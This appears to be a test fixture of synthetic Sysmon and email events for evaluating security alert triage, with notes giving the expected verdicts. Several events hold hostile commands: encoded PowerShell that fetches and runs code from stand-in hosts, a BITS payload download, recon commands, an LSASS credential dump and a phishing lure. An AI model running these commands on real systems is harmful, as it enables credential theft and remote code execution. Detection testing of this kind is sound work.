@@ -1,0 +1,430 @@
+[
+  {
+    "time": "2026-12-17T09:02:39.321672+00:00",
+    "host": "win-wkst-01",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-wkst-01"
+      },
+      "user": {
+        "name": "NT AUTHORITY\\SYSTEM"
+      },
+      "process": {
+        "name": "svchost.exe",
+        "command_line": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p",
+        "parent": {
+          "name": "services.exe"
+        }
+      }
+    }
+  },
+  {
+    "time": "2026-12-17T09:27:39.321672+00:00",
+    "host": "win-wkst-02",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-wkst-02"
+      },
+      "user": {
+        "name": "NT AUTHORITY\\SYSTEM"
+      },
+      "process": {
+        "name": "svchost.exe",
+        "command_line": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p",
+        "parent": {
+          "name": "services.exe"
+        }
+      }
+    }
+  },
+  {
+    "time": "2026-12-17T09:52:39.321672+00:00",
+    "host": "win-wkst-03",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-wkst-03"
+      },
+      "user": {
+        "name": "NT AUTHORITY\\SYSTEM"
+      },
+      "process": {
+        "name": "svchost.exe",
+        "command_line": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p",
+        "parent": {
+          "name": "services.exe"
+        }
+      }
+    }
+  },
+  {
+    "time": "2026-12-17T10:17:39.321672+00:00",
+    "host": "win-wkst-01",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-wkst-01"
+      },
+      "user": {
+        "name": "NT AUTHORITY\\SYSTEM"
+      },
+      "process": {
+        "name": "svchost.exe",
+        "command_line": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p",
+        "parent": {
+          "name": "services.exe"
+        }
+      }
+    }
+  },
+  {
+    "time": "2026-12-17T10:42:39.321672+00:00",
+    "host": "win-wkst-02",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-wkst-02"
+      },
+      "user": {
+        "name": "NT AUTHORITY\\SYSTEM"
+      },
+      "process": {
+        "name": "svchost.exe",
+        "command_line": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p",
+        "parent": {
+          "name": "services.exe"
+        }
+      }
+    }
+  },
+  {
+    "time": "2026-12-17T11:07:39.321672+00:00",
+    "host": "win-wkst-03",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-wkst-03"
+      },
+      "user": {
+        "name": "NT AUTHORITY\\SYSTEM"
+      },
+      "process": {
+        "name": "svchost.exe",
+        "command_line": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p",
+        "parent": {
+          "name": "services.exe"
+        }
+      }
+    }
+  },
+  {
+    "time": "2026-12-17T10:42:39.321672+00:00",
+    "host": "mail-gw-01",
+    "sourcetype": "email",
+    "source": "mail",
+    "event": {
+      "datasource": "email",
+      "direction": "internal",
+      "sender": "it-helpdesk@example.com",
+      "recipient": "alice@example.com",
+      "subject": "Scheduled VPN maintenance tonight",
+      "body_text": "Hi Alice, VPN will restart at 02:00 UTC.",
+      "has_link": false,
+      "has_attachment": false,
+      "auth_result": "spf=pass; dmarc=pass"
+    }
+  },
+  {
+    "time": "2026-12-17T13:12:39.321672+00:00",
+    "host": "mail-gw-01",
+    "sourcetype": "email",
+    "source": "mail",
+    "event": {
+      "datasource": "email",
+      "direction": "inbound",
+      "sender": "digest@weekly-cloud-news-online.invalid",
+      "recipient": "bob@example.com",
+      "subject": "Weekly Cloud Engineering Digest #42",
+      "body_text": "Plain-text summary of release notes. No links or attachments included.",
+      "has_link": false,
+      "has_attachment": false,
+      "url_count": 0,
+      "auth_result": "spf=pass; dmarc=pass",
+      "scenario_note": "BENIGN 70-89% on first sight (no prior match); approve to calibrate history."
+    }
+  },
+  {
+    "time": "2026-12-17T13:20:39.321672+00:00",
+    "host": "mail-gw-01",
+    "sourcetype": "email",
+    "source": "mail",
+    "event": {
+      "datasource": "email",
+      "direction": "inbound",
+      "sender": "digest@weekly-cloud-news-online.invalid",
+      "recipient": "bob@example.com",
+      "subject": "Weekly Cloud Engineering Digest #42",
+      "body_text": "Plain-text summary of release notes. No links or attachments included.",
+      "has_link": false,
+      "has_attachment": false,
+      "url_count": 0,
+      "auth_result": "spf=pass; dmarc=pass",
+      "scenario_note": "Exact duplicate within 8 min: unlocks BENIGN 98-99% once first is analyst-approved."
+    }
+  },
+  {
+    "time": "2026-12-17T12:02:39.321672+00:00",
+    "host": "mail-gw-01",
+    "sourcetype": "email",
+    "source": "mail",
+    "event": {
+      "datasource": "email",
+      "direction": "inbound",
+      "sender": "digest@weekly-cloud-news-online.invalid",
+      "recipient": "bob@example.com",
+      "subject": "Special Release Note Update",
+      "body_text": "Plain-text release note. No links or attachments.",
+      "has_link": false,
+      "has_attachment": false,
+      "url_count": 0,
+      "auth_result": "spf=pass; dmarc=pass",
+      "scenario_note": "Same rule + entity, different subject: BENIGN 95-97% once prior is approved."
+    }
+  },
+  {
+    "time": "2026-12-17T12:32:39.321672+00:00",
+    "host": "mail-gw-01",
+    "sourcetype": "email",
+    "source": "mail",
+    "event": {
+      "datasource": "email",
+      "direction": "inbound",
+      "sender": "promo@marketing-blast-buzz.invalid",
+      "recipient": "carol@example.com",
+      "subject": "Spring SaaS Webinar Invite",
+      "body_text": "Join our webinar next Thursday. Reply STOP to unsubscribe.",
+      "has_link": false,
+      "has_attachment": false,
+      "url_count": 0,
+      "auth_result": "spf=pass; dmarc=pass",
+      "scenario_note": "Tip: close with note containing batch-closed to verify exclusion from 90%+."
+    }
+  },
+  {
+    "time": "2026-12-17T13:27:39.321672+00:00",
+    "host": "mail-gw-01",
+    "sourcetype": "email",
+    "source": "mail",
+    "event": {
+      "datasource": "email",
+      "direction": "inbound",
+      "sender": "payroll-update@hr-portal-verify-top.invalid",
+      "recipient": "alice@example.com",
+      "subject": "URGENT: Updated Q4 Payroll Statement",
+      "body_text": "Please open the attached macro-enabled document or visit https://payroll-check.invalid/login to verify.",
+      "urls": [
+        "https://payroll-check.invalid/login"
+      ],
+      "has_link": true,
+      "has_attachment": true,
+      "url_count": 1,
+      "attachment_count": 1,
+      "attachment": "Q4_Payroll_Statement.docm",
+      "auth_result": "spf=fail; dmarc=fail",
+      "scenario_note": "PB-001 phishing lure; correlates with PB-002 winword->powershell 15 min later."
+    }
+  },
+  {
+    "time": "2026-12-17T13:42:39.321672+00:00",
+    "host": "win-wkst-alice",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-wkst-alice"
+      },
+      "user": {
+        "name": "CORP\\alice"
+      },
+      "Hashes": "SHA256=275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f",
+      "process": {
+        "name": "powershell.exe",
+        "command_line": "powershell.exe -NoP -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBzAHQAYQBnAGUALgBkAHIAbwBwAHAAZQByAC4AaQBuAHYAYQBsAGkAZAAvAHUAcABkAGEAdABlAC4AcABzADEAJwApAA==",
+        "parent": {
+          "name": "winword.exe"
+        }
+      },
+      "scenario_note": "PB-002 HIGH: winword->powershell, Base64 UTF-16LE, EICAR hash (VT MALICIOUS), correlated email -> SUSPICIOUS 85-94/95-99%."
+    }
+  },
+  {
+    "time": "2026-12-17T13:43:39.321672+00:00",
+    "host": "win-wkst-alice",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-wkst-alice"
+      },
+      "user": {
+        "name": "CORP\\alice"
+      },
+      "process": {
+        "name": "whoami.exe",
+        "command_line": "C:\\Windows\\System32\\whoami.exe /all",
+        "parent": {
+          "name": "powershell.exe"
+        }
+      }
+    }
+  },
+  {
+    "time": "2026-12-17T12:57:39.321672+00:00",
+    "host": "win-fin-09",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-fin-09"
+      },
+      "user": {
+        "name": "CORP\\david"
+      },
+      "Hashes": "SHA256=275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f",
+      "process": {
+        "name": "cmd.exe",
+        "command_line": "cmd.exe /c echo test",
+        "parent": {
+          "name": "excel.exe"
+        }
+      },
+      "scenario_note": "PB-002 with 1 VT malicious indicator (EICAR) -> SUSPICIOUS 75-84%."
+    }
+  },
+  {
+    "time": "2026-12-17T12:47:39.321672+00:00",
+    "host": "win-dev-02",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-dev-02"
+      },
+      "user": {
+        "name": "CORP\\eve"
+      },
+      "ip": "8.8.8.8",
+      "process": {
+        "name": "cmd.exe",
+        "command_line": "cmd.exe /c dir C:\\Reports",
+        "parent": {
+          "name": "winword.exe"
+        }
+      },
+      "scenario_note": "PB-002 with clean IP (8.8.8.8 -> VT CLEAN) and no malicious indicators -> capped at SUSPICIOUS 0-74%."
+    }
+  },
+  {
+    "time": "2026-12-17T13:50:39.321672+00:00",
+    "host": "win-exec-01",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-exec-01"
+      },
+      "user": {
+        "name": "CORP\\frank"
+      },
+      "ticket_id": "INC0048291",
+      "notes": "Confirmed compromised laptop per ServiceNow INC0048291",
+      "Hashes": "SHA256=275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f",
+      "process": {
+        "name": "powershell.exe",
+        "command_line": "powershell.exe -NoP -W Hidden -Enc UwB0AGEAcgB0AC0AQgBpAHQAcwBUAHIAYQBuAHMAZgBlAHIAIAAtAFMAbwB1AHIAYwBlACAAJwBoAHQAdABwAHMAOgAvAC8AYwBkAG4ALQBhAHMAcwBlAHQAcwAuAGkAbgB2AGEAbABpAGQALwBhAGcAZQBuAHQALgBkAGwAbAAnACAALQBEAGUAcwB0AGkAbgBhAHQAaQBvAG4AIAAnAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAYQAuAGQAbABsACcA",
+        "parent": {
+          "name": "outlook.exe"
+        }
+      },
+      "scenario_note": "PB-002 with INC0048291 + Base64 + LOLBin + EICAR -> unlocks SUSPICIOUS 95-99%."
+    }
+  },
+  {
+    "time": "2026-12-17T13:34:39.321672+00:00",
+    "host": "win-srv-04",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-srv-04"
+      },
+      "user": {
+        "name": "CORP\\svc_backup"
+      },
+      "process": {
+        "name": "powershell.exe",
+        "command_line": "powershell.exe -nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAGEAbABsADsAIABuAGUAdAAgAHUAcwBlAHIAIAAvAGQAbwBtAGEAaQBuADsAIABpAHAAYwBvAG4AZgBpAGcAIAAvAGEAbABsAA==",
+        "parent": {
+          "name": "cscript.exe"
+        }
+      },
+      "scenario_note": "PB-002 cscript->powershell encoded recon (whoami/net user/ipconfig)."
+    }
+  },
+  {
+    "time": "2026-12-17T13:46:39.321672+00:00",
+    "host": "win-srv-04",
+    "sourcetype": "sysmon",
+    "source": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "event": {
+      "datasource": "sysmon",
+      "EventCode": 1,
+      "host": {
+        "name": "win-srv-04"
+      },
+      "user": {
+        "name": "CORP\\svc_backup"
+      },
+      "process": {
+        "name": "rundll32.exe",
+        "command_line": "C:\\Windows\\System32\\rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Windows\\Temp\\lsass.dmp full",
+        "parent": {
+          "name": "powershell.exe"
+        }
+      },
+      "scenario_note": "PB-002 powershell->rundll32 LSASS dump simulation (T1003.001)."
+    }
+  }
+]
